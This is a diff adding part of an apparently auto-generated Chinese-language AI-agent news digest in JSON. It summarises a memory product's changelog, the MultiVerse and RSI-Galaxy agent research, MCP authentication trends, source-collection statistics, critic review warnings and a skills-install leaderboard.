+          ]
+        }
+      ],
+      "technical_analysis": "编辑推断：3.x 主线是把记忆当作有生命周期的数据。结束日期让行程、报价等暂时事实到期后退出检索，30 天恢复窗口为误设兜底；代价是过期需人工维护，过早会丢长期偏好。作用域拆分收窄检索范围，也可能漏检跨作用域信息。3.1 提到把上下文分成两部分以保持 prompt 开头稳定，可能是在配合 prompt caching，但来源未说明两者关系。",
+      "deep_dive": [
+        {
+          "heading": "检索可解释性与导出字段",
+          "content": "3.0（2026-12-24）在 Playground 支持以任一用户身份搜索，每条结果展示分数构成：语义接近度、词匹配、是否新鲜、出现频率；发现不对可就地修正该记忆并重跑搜索，API 通过 explain: true 获取同样细节。3.1（2026-12-25）让 Export 的 JSON Lines 文件额外带上记忆的 agent、conversation 与 end date；Export 本身在 2.1 已出现。编辑推断：这些字段是离线核对召回过滤的前提。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "heading": "迁移、清理与失败重试",
+          "content": "3.0 支持从 Mem0、Supermemory、Zep 或文件导入记忆；提供 Bulk edit 批量移动、导出、删除，Clean-up 审查可能重复或互相矛盾的记忆，Memory history 查看旧版本并回退，Undo 恢复刚删除的记忆。Saves 显示每次保存的结果并可重试失败项，繁忙账号不再拖住他人；复用已失败的 Idempotency-Key 会返回 409 并说明原因。3.1 的 30 天找回与这些维护手段构成同一条数据生命周期。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "heading": "召回测试与 SDK 的落地边界",
+          "content": "Recall tests 在 3.0 出现，3.1 明确可在 CI 中让构建失败；TypeScript SDK 0.5.0 已覆盖 imports、retries、history、explain 与 recall tests，3.1 新增 Python SDK（pip install coere-forge）和可读取用量与日志的 Coere CLI。运维侧，3.0 起轮换具 Settings scope 的 key 需 Owner 或 Admin，2.1 的旧 key 在轮换后仍有效 24 小时。所供 changelog 摘录未说明断言阈值与测试数据存放方式。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "heading": "配额调整背后的检索假设",
+          "content": "2.2（2026-12-17）把 Pro 每月搜索提到 500,000（原 250,000）、Starter 提到 50,000（原 20,000），同时把使用其 AI 的 saves 下调到 Pro 75,000、Starter 20,000；超额 saves 从 $1.00 降至 $0.60/1,000，searches 从 $0.10 降至 $0.05/1,000。厂商称应用搜索记忆的频率远高于写入。编辑推断：过期与更窄作用域可能改变搜索/写入比例，但来源未给数据，需验证。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        }
+      ],
+      "evidence_note": "读到的是 coere.ai/changelog 页面正文摘录，覆盖 1.0 至 3.1 各版本条目；未获得 API 参考、SDK 文档、定价页细节，也无独立评测或第三方复现。3.1 结束日期对评分与缓存的具体行为、CI 召回测试的配置与阈值均未给出。",
+      "application": "建议先在 staging 用 explain: true 核对召回构成，再把 3.1 的 CI 召回测试接入回归门禁，观察误报后再扩大范围。",
+      "caveats": "只有官方 changelog 摘录，无 API 文档与独立评测；过期对评分和成本的影响、召回测试的断言配置均未说明。",
+      "confidence": 0.7,
+      "relevance_tags": [
+        "Agent Memory",
+        "Coere Forge",
+        "MCP",
+        "召回测试",
+        "SDK",
+        "记忆生命周期"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-503c868ba4f9",
+          "source_id": "tinyfish-discovery",
+          "url": "https://coere.ai/changelog",
+          "title": "What's new in Coere Forge",
+          "publisher": "coere.ai",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:14.330701Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-3014cc40d5355ec490d279e6de16fc05",
+      "event_id": "91cc00cc-a603-50dd-9fed-9c93b925ce1b",
+      "type": "news",
+      "title": "MultiVerse：最强模型仍失败近三成任务",
+      "source": "inscraper.com",
+      "published_at": "2026-12-25T00:00:00Z",
+      "canonical_url": "https://inscraper.com/day/2026-12-25",
+      "summary": "Google DeepMind 发布 MultiVerse 基准，在 Gmail、Slack 等服务的复刻环境中让 12 个模型执行任务，最好的模型仍有近三分之一的任务失败；部分场景考察模型在信息缺失时是否主动追问。同期一项研究提出 ReSink，用于修复混合模型淘汰 KV 后的重复循环问题。",
+      "why_it_matters": "如果 Agent 要替用户发邮件或发消息，信息缺失时能否识别并主动追问需要显式设计和测试。MultiVerse 把这类场景放进复刻环境评测，对 harness 和提示设计有参考价值；来源未给出失败占比，也未比较工具调用与追问的归因。",
+      "key_facts": [
+        {
+          "fact": "Google DeepMind 发布 MultiVerse 基准，在 Gmail、Slack 等服务的复刻环境中让 12 个模型执行任务，最好的模型仍有近三分之一的任务失败。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "fact": "该基准的部分场景用于考察模型是否识别缺失信息并主动询问；原文此句在摘录中被截断，具体设定未给出。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "fact": "ReSink 针对“旧 KV 条目被淘汰但仍保留 recurrent state”导致的重复循环，只从零状态重算边界 token，无需训练，延迟增加不到 0.7%，报告称可稳定至 1M token。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        }
+      ],
+      "technical_analysis": "MultiVerse 把评测放进 Gmail、Slack 等服务的复刻环境，并让 12 个模型执行任务；部分场景考察信息缺失时是否主动追问。来源未说明任务是否涉及跨应用状态变化，也未给出失败类型划分，因此不能把它概括为只衡量信息缺口判断；更稳妥的解读是它为 harness 的规划与澄清策略提供了评测线索（编辑推断）。ReSink 针对混合模型淘汰旧 KV 却保留 recurrent state 导致的重复循环，只从零状态重算边界 token。",
+      "deep_dive": [
+        {
+          "heading": "MultiVerse：复刻环境与追问场景",
+          "content": "摘要称 Google DeepMind 的 MultiVerse 在 Gmail、Slack 等服务的复刻环境中让 12 个模型执行任务，最好的模型仍有近三分之一的任务失败；部分场景测试模型在信息缺失时是否主动追问。所给摘录在“Some scenarios test whether...”处截断，未给出任务总数、失败类型划分、追问场景的具体设定，也未说明任务是否要求跨应用状态变化。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "heading": "ReSink 的机制与报告口径",
+          "content": "摘要称，研究覆盖九个混合架构家族，这些模型把 attention 与 recurrent 层混用；当旧 KV 条目被淘汰而 recurrent 层携带状态仍保留时，该状态会在边界 token 处抹掉 attention sink，输出开始重复。ReSink 只从零状态评估这个边界 token，无需训练，延迟增加不到 0.7%，作者报告可稳定至 1M token。来源未说明其余计算是否完全不变，也未给出代码或独立复现。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "heading": "RSI-Galaxy 的任务构建与训练结果",
+          "content": "同一汇总页还提到 RSI-Galaxy：它固定主循环，按任务优化 prompts、planning、tools、memory 和 context compaction 五个 harness 模块，并从 1,000 多个开源 MCP 服务构建超过 10,000 个可验证任务；随后用成功运行轨迹微调 Qwen3.6-27B，在三个 benchmark 上平均 64.93，而用静态 harness 运行结果训练时为 56.55。来源没有说明这套流程与 MultiVerse 的评测存在对照关系，因此不能直接并列推断。",
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是 inscraper.com 每日汇总页的摘录（22 条中的前几条），属二手摘要而非论文全文；MultiVerse 的任务集规模、失败类型划分、追问场景设定，以及 ReSink 的实现细节、代码和独立复现均未获得，相关英文原句在摘录中被截断。",
+      "application": "建议先把“信息不足即追问”写成发信和发消息的测试用例；如部署混合模型长上下文，可跟踪 ReSink 实现。",
+      "caveats": "仅为二手摘要：MultiVerse 的任务数量、指标定义与追问设定被截断；ReSink 延迟与 1M token 稳定性为作者自报，未见代码或独立复现。",
+      "confidence": 0.55,
+      "relevance_tags": [
+        "benchmark",
+        "Agent",
+        "agent harness",
+        "MultiVerse",
+        "混合模型",
+        "KV cache",
+        "长上下文"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-e11be27d6f1e",
+          "source_id": "tinyfish-discovery",
+          "url": "https://inscraper.com/day/2026-12-25",
+          "title": "AI news from December 25, 2026",
+          "publisher": "inscraper.com",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:50.054491Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-e11be27d6f1e"
+          ]
+        }
+      ]
+    }
+  ],
+  "trends": [
+    {
+      "summary": "本期 MCP 安全材料分别讨论规范引文、远程服务认证与测试流程：dev.to 两篇文章分别引述 MCP Tools 规范关于非可信服务器 tool annotations 的要求、token 受众与租户隔离，并援引 2026 年 5 月扫描称 7,973 个公网远程 MCP 服务器中 40.55% 未启用认证；picussecurity.com 的博客给出五步测试法，并建议在工具变更等触发下复测。",
+      "ref_ids": [
+        "ref-9d7b6180387d",
+        "ref-5339b7cce297",
+        "ref-69ef6e772f8f"
+      ]
+    },
+    {
+      "summary": "本期多篇材料强调 Agent 评测与复用受运行设置影响：SkillsBench 榜单提示 harness、工具、prompt、尝试数与 benchmark 版本都会实质影响结果，应在同一报告上下文内比较；llmbenchmarks.io 的指南要求 release、版本、任务窗口、指标、单位、工具、agent 设置和评测程序一致才进入同一排名；dev.to 文章则称最小便携 skill 文件夹可在 Claude Code 与 Codex 间复用，但含 hooks、权限或工具专有扩展时需按客户端适配。",
+      "ref_ids": [
+        "ref-1632426f2fd1",
+        "ref-7e85c901faf5",
+        "ref-1812fc35c0ec"
+      ]
+    },
+    {
+      "summary": "多 Agent 材料分别讨论编排模式与领导选拔：community.aws 的 Strands 文章比较 agents-as-tools、handoffs、swarms、graphs 四种模式，并建议先从一个 agent 起步、仅在 eval 显示职责混淆时拆分；arxiv.org 的论文用跨回合聚合的 Leadership Performance Index（LPI）替代原始轨迹拼接，并在最高分 Agent 的运行平均 LPI 达到阈值时才任命 Leader，摘要称与轨迹拼接持平且上下文开销更低。",
+      "ref_ids": [
+        "ref-987a213589a9",
+        "ref-03a2e9933cb6"
+      ]
+    },
+    {
+      "summary": "多篇报道同一 RSI-Galaxy 论文：框架分 Evolve、Scale、Internalize 三阶段，在 DeepSeek-V4.1-Flash-1017 上以 ReAct 为底座演化，在 Codex 运行时/harness 上平均提升 4.48 个百分点；蒸馏进 Qwen3.6-27B 后在原生 harness 下三基准平均 64.93 对 56.55。数据收集阶段报告训练池覆盖率 52.4%→79.5%、0/4 困难样本覆盖 65.4%、中位轮次 40→24；论文报道未披露演化后 harness 的部署推理成本，这些轮次与覆盖率数据属于数据收集和训练阶段。",
+      "ref_ids": [
+        "ref-78b1c0977030",
+        "ref-3926587fc9b9",
+        "ref-34d9edbee2d6",
+        "ref-b0d6bb7dcd57"
+      ]
+    }
+  ],
+  "briefing": {
+    "headline": "本期关注 Agent harness、MCP 安全与评测口径",
+    "takeaway": "本期多篇材料显示 harness、skill 与安全边界会显著影响 Agent 结果，但不能据此断言“从模型转向”：最小便携 SKILL.md 仅在限定条件下跨 Claude Code/Codex 复用，含 hooks、权限或工具专有扩展时需适配；MCP 安全材料关注鉴权、token 受众、租户隔离与变更后复测；多 Agent 文章比较编排模式与阈值制 Leader 选拔；评测指南与 SkillsBench 榜单强调 harness、工具、prompt、尝试数和版本一致才可比较。Leto 与 RIO 两个案例分别展示执行前校验/降级与可证伪探针/缺项弃答，但不能外推为生产系统普遍做法；RSI-Galaxy 的轮次与覆盖率数据属于数据收集和训练阶段，论文报道未披露演化后 harness 的部署推理成本。",
+    "actions": [
+      "固定 harness、工具、prompt、尝试数与 benchmark 版本，在同一设置下比较；skill 若含 hooks、权限或工具专有扩展，按客户端适配，不以格式共享替代权限配置。",
+      "MCP 部署补齐鉴权、token 受众与租户隔离，工具定义或权限变化后复测；敏感操作确认与显示输入属于文章建议，不应写成规范强制。",
+      "有作者建议多 Agent 先单 Agent 起步，仅在 eval 显示职责混淆时拆分；该建议来自单一 AWS/Strands 作者，不是行业共识。"
+    ],
+    "read_minutes": 15
+  },
+  "source_stats": {
+    "raw_candidates": 40,
+    "shortlist": 14,
+    "sources": 1,
+    "coverage": {
+      "discovery": {
+        "queries": [
+          {
+            "phase": "discovery",
+            "query": "(\"Agent\" OR \"MCP\" OR \"RAG\" OR \"Memory\" OR \"Evaluation\" OR \"Enterprise AI\" OR \"AI coding\") new research methods replication benchmark findings",
+            "lane": "research",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "(\"Agent\" OR \"MCP\" OR \"RAG\" OR \"Memory\" OR \"Evaluation\" OR \"Enterprise AI\" OR \"AI coding\") open source tools release implementation deployment experience",
+            "lane": "engineering",
+            "status": "ok",
+            "count": 5
+          },
+          {
+            "phase": "discovery",
+            "query": "(\"Agent\" OR \"MCP\" OR \"RAG\" OR \"Memory\" OR \"Evaluation\" OR \"Enterprise AI\" OR \"AI coding\") product API pricing licensing availability changes",
+            "lane": "ecosystem",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "(\"Agent\" OR \"MCP\" OR \"RAG\" OR \"Memory\" OR \"Evaluation\" OR \"Enterprise AI\" OR \"AI coding\") independent evaluation limitations security incident technical debate",
+            "lane": "discussion",
+            "status": "ok",
+            "count": 3
+          },
+          {
+            "phase": "discovery",
+            "query": "LLM agent architecture planning tool use multi-agent evaluation replication",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "LLM Agent 规划 工具调用 多智能体 评测 复现",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "Model Context Protocol MCP server client security interoperability engineering",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "Model Context Protocol MCP 服务器 客户端 安全 互操作 工程实践",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "retrieval augmented generation RAG evaluation hallucination enterprise deployment",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "discovery",
+            "query": "RAG 检索增强生成 评测 幻觉 企业落地",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "followup",
+            "query": "RSI-Galaxy MCP services Qwen3.6 SkillsBench arxiv 2612.41368 methodology baseline code data",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "followup",
+            "query": "MikroTik MCP 7.19.0 Automation Studio run_routeros_command reason dangerous annotations breaking changes",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "followup",
+            "query": "TencentDB Agent Memory 团队级记忆 版本 权限 架构 文档",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          },
+          {
+            "phase": "followup",
+            "query": "BenchSage executable agent benchmarks plain-language requests 269 skills methodology code results",
+            "lane": "topic",
+            "status": "ok",
+            "count": 10
+          }
+        ],
+        "followups": [
+          {
+            "seed_id": "s12",
+            "query": "RSI-Galaxy MCP services Qwen3.6 SkillsBench arxiv 2612.41368 methodology baseline code data",
+            "language": "en",
+            "purpose": "候选仅有二手博客摘要，需核实原论文的实验设置、基线是否公平、SkillsBench 提升是否受污染或数据泄漏影响，以及代码和评测数据是否可复现。"
+          },
+          {
+            "seed_id": "s5",
+            "query": "MikroTik MCP 7.19.0 Automation Studio run_routeros_command reason dangerous annotations breaking changes",
+            "language": "en",
+            "purpose": "需核实 Automation Studio/Flight Recorder 的官方功能与限制，以及原始 CLI 强制 reason、危险工具风险标注变更对现有客户端审批规则的实际影响。"
+          },
+          {
+            "seed_id": "s9",
+            "query": "TencentDB Agent Memory 团队级记忆 版本 权限 架构 文档",
+            "language": "zh",
+            "purpose": "候选描述仅有概念性摘要，需核实团队级记忆的权限模型、版本有效性判定、Agent 分发机制、部署限制及是否有公开评测。"
+          },
+          {
+            "seed_id": "s20",
+            "query": "BenchSage executable agent benchmarks plain-language requests 269 skills methodology code results",
+            "language": "en",
+            "purpose": "需核实 BenchSage 的四角色构建流程、269 个技能的来源与质量控制、执行式验证方法、已发布结果及代码和数据可用性。"
+          }
+        ],
+        "limitations": [],
+        "found_by_type": {
+          "news": 99,
+          "paper": 14,
+          "blog": 12,
+          "github": 3
+        },
+        "undated_leads": 30,
+        "page_fetch": [
+          {
+            "url": "https://arxivsignals.io/papers/2612.39727",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://medium.com/p/3f740de474f9",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://thenextgentechinsider.com/pulse/wavestone-ai-lab-source-code-study-of-eleven-coding-agent-harnesses-published-26ca1b033d3ef44b",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://arxiv.org/pdf/2612.39831v1",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://www.remio.ai/articles/agent-venus-release-targets-safer-ai-agents",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://arxiv.org/html/2612.40707",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://www.jmir.org/2026/1/e108791",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://l.meta.ai/?h=AUB6y4mD2SBHfaOe5KYZgwS2ZA_fSRy_PhMpCyxaTYYMyraBHyh8Mj6hzwWzYcOISEz91TFw_x2lO1_8808kaTrRwNLgLYtX-buDt5FBDZ3udTBqbKDj1JZhixdLGh3R5tFLfWYdi5lz5dAMJAO-43xdoRQ&u=https%3A%2F%2Flabs.scale.com%2Fleaderboard%2Fmcp_atlas",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://mlq.ai/news/rsi-galaxy-distills-1000-mcp-services-lifts-qwen36-skillsbench-137-pts",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://xerj.org/science/memory-as-program-memap",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://github.com/TencentCloud/tencentdb-agent-memory",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://huggingface.co/papers?q=agent+improvement",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://dokploy.com/",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://arxiv.org/html/2612.38522v1",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://supermemory.ai/",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://help.aliyun.com/zh/model-studio/application-release-notes",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://memorysync.io/changelog",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://spiritt.ai/resources/guides/enterprise-ai-agent-platform-pricing",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://aisa.one/",
+            "status": "failed",
+            "error": "CollectionError"
+          },
+          {
+            "url": "https://docs.keenable.ai/changelog",
+            "status": "failed",
+            "error": "CollectionError"
+          }
+        ]
+      },
+      "eligible_by_type": {
+        "news": 35,
+        "paper": 2,
+        "blog": 3
+      },
+      "shortlist_by_type": {
+        "paper": 2,
+        "news": 21,
+        "blog": 2
+      },
+      "selected_by_type": {
+        "news": 11,
+        "paper": 2,
+        "blog": 1
+      },
+      "excluded_reasons": {
+        "不在本次阅读时间范围内": 2070,
+        "缺少可核验发布日期，也没有受限搜索时间窗": 25,
+        "预发布版本，稳定版优先": 1,
+        "同包有更新的稳定版": 1
+      },
+      "editor_rejections": [
+        {
+          "raw_item_id": "0be789a9532b0d0ad141149fd6a2004b29a96806b854cbbe4d6867b1b07b2012",
+          "reason": "泛化架构综述，缺少新增证据"
+        },
+        {
+          "raw_item_id": "875ab2d9d473b06ee4b23ed6ba633cc9a64ade926d1f4fa87787f7d51035415a",
+          "reason": "厂商转型案例，偏宣传"
+        },
+        {
+          "raw_item_id": "f57538424f5e852d8430fefb599a5241143bd759b4540a5401670c7412b92f72",
+          "reason": "无正文，仅标题"
+        },
+        {
+          "raw_item_id": "4902ecbdc26dad3e4499506c1629d20a95d6c32d65406c4b552cd7d792068962",
+          "reason": "路由器垂直目录，非核心"
+        },
+        {
+          "raw_item_id": "1a60da8118dfe4e796f80e86df360a6a101c7a454a846a3bafb17f1099ef1630",
+          "reason": "聚合页噪声，无单一正文"
+        },
+        {
+          "raw_item_id": "09e6af67042e961429b61c7dcecb0e8e7db66c6a6f22f1b8b1e2080cda91cd5a",
+          "reason": "正文缺失，仅片段"
+        },
+        {
+          "raw_item_id": "cd29385934eafb4778a34e2f137c9e33dd93a8dfec351b7a8efd8e8eda14ae7f",
+          "reason": "厂商自报基准，缺独立验证"
+        },
+        {
+          "raw_item_id": "c8fd8ca39f6559ecd57cf905fd8ad127a9934ca72d0a2e1e421e903ee253f29c",
+          "reason": "医疗垂直MCP，非兴趣范围"
+        },
+        {
+          "raw_item_id": "83cf05740de4aad1baaaea30ae5d9cdc900d6bb760cf432d7d011e090e929e73",
+          "reason": "正文被拦截，无法验证"
+        },
+        {
+          "raw_item_id": "e38b8007b3ff034d48b997278103f124a3b16ef980ba28b31f83caf068ac7e69",
+          "reason": "无正文，产品体验标题"
+        },
+        {
+          "raw_item_id": "e2c3dab62645ee78680cf77ca33053e35ce6a4491d2edfa1fdf907c0801694f9",
+          "reason": "无正文，泛化SEO内容"
+        }
+      ],
+      "scope_note": "仅检查本次已搜索和采集的覆盖，不能证明互联网热点无遗漏。"
+    },
+    "practice": {
+      "window_days": 7,
+      "queries": [
+        {
+          "query": "\"Agent Skills\" SKILL.md implementation workflow repository test",
+          "lane": "skill",
+          "status": "ok",
+          "count": 10
+        },
+        {
+          "query": "\"Model Context Protocol\" production deployment authentication security",
+          "lane": "mcp",
+          "status": "ok",
+          "count": 5
+        },
+        {
+          "query": "site:github.com \"MCP server\" installation configuration tools",
+          "lane": "mcp",
+          "status": "ok",
+          "count": 10
+        },
+        {
+          "query": "\"AI coding agent\" testing code review CI workflow repository",
+          "lane": "ai_coding",
+          "status": "ok",
+          "count": 10
+        },
+        {
+          "query": "\"AI agent\" evaluation observability production failure postmortem",
+          "lane": "agent_workflow",
+          "status": "ok",
+          "count": 10
+        },
+        {
+          "query": "RAG agent production benchmark latency cost implementation case study",
+          "lane": "rag_eval",
+          "status": "ok",
+          "count": 10
+        }
+      ],
+      "registry": {
+        "returned": 200,
+        "unique_with_repository": 37,
+        "skipped_without_repository": 127,
+        "status": "ok",
+        "candidates": 37
+      },
+      "repository_verification": {
+        "attempted": 8,
+        "verified": 7,
+        "failed": 1
+      },
+      "page_fetch": [
+        {
+          "url": "https://developers.google.com/maps/ai/agent-skills",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://docs.databricks.com/gcp/en/agents/uc-skills/create-share-uc-skills",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://www.wiz.io/academy/ai-security/model-context-protocol-security",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://learn.microsoft.com/en-us/azure/foundry/agents/how-to/mcp-authentication",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://docs.cloud.google.com/apigee/docs/api-platform/apigee-mcp/apigee-mcp-overview",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://www.picussecurity.com/resource/blog/mcp-security-testing-how-to-test-mcp-servers-and-agent-tools-for-abuse",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://firebase.google.com/docs/studio/mcp-servers",
+          "status": "failed",
+          "error": "CollectionError"
+        },
+        {
+          "url": "https://github.com/microsoft/vscode/issues/354686",
+          "status": "failed",
+          "error": "CollectionError"
+        }
+      ],
+      "limitations": [
+        "MCP Registry 本次最多读取 200 条更新"
+      ],
+      "discovered": 91,
+      "qualification": {
+        "leads": 70,
+        "qualified": 5,
+        "rejected": {
+          "案例缺少工作流、结果或限制": 60,
+          "研究论文不直接充当工程实践": 5
+        },
+        "stale_disqualified": 47,
+        "history_duplicates": 0
+      }
+    },
+    "skill_radar": {
+      "enabled": true,
+      "scope": "tech_and_agent",
+      "recorded": true,
+      "platform": "skills.sh + GitHub + clawhub.ai",
+      "candidate_pool_size": 1519,
+      "excluded_count": 483,
+      "limitations": [
+        "skills.sh 官方 /trending 与 /hot 已下线，增量改用本地日快照差值（无前日快照时回退近 7 天安装量）"
+      ]
+    },
+    "generation_fallbacks": [],
+    "generation_models": [
+      "deepseek-v4.1-flash:1214",
+      "typesafe/jev-1.14-20261014"
+    ]
+  },
+  "quality_report": {
+    "passed": true,
+    "hard_failures": [],
+    "warnings": [
+      "Critic 仍有 22 项声明需要人工核验",
+      "Critic 提醒：[item-efa47c63e3165e69a13f5636d30c61e5] technical_analysis 结尾“这降低逐步规划的不确定性，但增加前置时延”标注为“（编辑推断）”，但两点均为原文陈述（降级不确定性、规划增加前置时延），建议改标为来源陈述或移至非推断段落。",
+      "Critic 提醒：[item-efa47c63e3165e69a13f5636d30c61e5] “上百 AI 应用生产落地”来自文章导读的团队自述，key_facts 标为“团队自述”而 summary 写作“文章称”，两种限定应统一，并在 summary 处明示无独立数据。",
+      "Critic 提醒：[item-efa47c63e3165e69a13f5636d30c61e5] caveats 的“开源与部署细节未说明”易与 Relax 开源混淆，建议明确“Leto 本身是否开源文中未提，仅 Relax 给出开源组织页链接”。",
+      "Critic 提醒：[item-efa47c63e3165e69a13f5636d30c61e5] key_facts 第 2 条把“按任务结构与时延、成本约束选择”和“四种方式可按需组合”合写成“按约束组合使用”，两句话出处不同，建议拆开表述。",
+      "Critic 提醒：[item-efa47c63e3165e69a13f5636d30c61e5] 来源为 woshipm.com 转载小红书技术 REDtech；标题与 summary 宜点明“转载/作者团队”，避免被读作网站原创报道。",
+      "Critic 提醒：[item-6fdce733b92a5649856fb2cfc876c407] key_facts 第 2 条的 1/3 与 3/3 来自文章故意植入缺陷的合成 demo 本地逻辑，不是 Shopify 服务端行为；建议在该条注明“demo 故意错误实现，非 Shopify 更新语义”。",
+      "Critic 提醒：[item-6fdce733b92a5649856fb2cfc876c407] deep_dive 第 2 节重复了 summary 已给出的 1/3→3/3 结果，建议此处侧重用例筛选与失败判据，减少结果复述。",
+      "Critic 提醒：[item-6fdce733b92a5649856fb2cfc876c407] deep_dive 称缺陷实现“会把两行一起改”，原文为可能性表述（can accidentally change both lines）；建议改为“示例中的错误实现会同时改动两行”。",
+      "Critic 提醒：[item-6fdce733b92a5649856fb2cfc876c407] 标题与 summary 的“兼容 Claude Code/Codex”仅由最小 SKILL.md 通过 Codex validator 支撑，未有 Codex 侧行为验证；可在表述中补一句“仅格式与校验器层面”。",
+      "Critic 提醒：[item-532971f3b6af578582a185835cc3a7ad] deep_dive 3 与 technical_analysis 将 handle 随机生成、过期、每个入站请求验认证、不得用客户端 user ID 称为“配套要求/要求”；来源置于“What to do instead”，应标为文章建议而非规范 MUST。",
+      "内容包含类似凭据的技术示例，请人工核验",
+      "部分趋势没有两个独立来源"
+    ],
+    "metrics": {
+      "item_count": 14,
+      "body_success_rate": 1.0,
+      "clue_item_count": 0,
+      "event_duplicate_rate": 0.0
+    },
+    "checked_at": "2026-12-25T22:28:45.803430+00:00"
+  },
+  "skill_radar": {
+    "recorded_at": "2026-12-25T22:03:10.984559Z",
+    "scope": "tech_and_agent",
+    "platform": "skills.sh + GitHub + clawhub.ai",
+    "candidate_pool_size": 1519,
+    "excluded_count": 483,
+    "top_cumulative": {
+      "skill_key": "vercel-labs/skills/find-skills",
+      "name": "find-skills",
+      "source": "vercel-labs/skills",
+      "url": "https://www.skills.sh/vercel-labs/skills/find-skills",
+      "platform": "skills.sh",
+      "category": "agent_core",
+      "is_official": true,
+      "description": "帮助用户发现并安装 Agent Skill,也可查询某任务是否已有对应 Skill。",
+      "metric_name": "累计安装量",
+      "metric_value": 4921302,
+      "cumulative_installs": 4921302,
+      "daily_growth": 3904,
+      "stars": 45075,
+      "repo_url": "https://github.com/vercel-labs/skills"
+    },
+    "top_daily_growth": {
+      "skill_key": "prisma/skills/prisma-client-api",
+      "name": "prisma-client-api",
+      "source": "prisma/skills",
+      "url": "https://www.skills.sh/prisma/skills/prisma-client-api",
+      "platform": "skills.sh",
+      "category": "coding",
+      "is_official": true,
+      "description": "提供 Prisma Client API 参考,覆盖模型查询、过滤、操作符与客户端方法。",
+      "metric_name": "过去 1 天新增安装",
+      "metric_value": 1178,
+      "cumulative_installs": 500004,
+      "daily_growth": 1178,
+      "stars": 87,
+      "repo_url": "https://github.com/prisma/skills"
+    },
+    "top_cumulative_list": [
+      {
+        "skill_key": "vercel-labs/skills/find-skills",
+        "name": "find-skills",
+        "source": "vercel-labs/skills",
+        "url": "https://www.skills.sh/vercel-labs/skills/find-skills",
+        "platform": "skills.sh",
+        "category": "agent_core",
+        "is_official": true,
